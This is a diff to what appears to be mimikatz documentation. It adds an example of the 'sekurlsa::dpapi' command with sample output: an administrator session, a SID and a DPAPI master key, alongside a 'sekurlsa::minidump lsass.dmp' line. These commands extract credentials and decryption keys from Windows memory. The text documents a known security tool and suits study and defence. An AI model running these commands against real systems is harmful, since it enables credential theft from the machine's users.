@@ -161,6 +161,19 @@ SID               : S-1-5-21-130452501-2365100805-3685010670-500
 
 ## dpapi
 
+```
+mimikatz # sekurlsa::dpapi
+
+Authentication Id : 0 ; 251812 (00000000:0003d7a4)
+Session           : Interactive from 1
+User Name         : Administrateur
+Domain            : CHOCOLATE
+SID               : S-1-5-21-130452501-2365100805-3685010670-500
+         [00000000]
+         * GUID :       {62f69fd3-0a99-4531-bf94-7442fdf1e411}
+         * Time :       01/05/2014 13:12:39
+         * Key :        8801bde168af739ab81aa32b79aa0ee4c27cb9c0dc94b6ab0a8516e650b4bdd565110ae1040d3e47add422454d92b307276bebdba7b23b2b2f8005066ede3580
+```
 ## minidump
 ```
 mimikatz # sekurlsa::minidump lsass.dmp
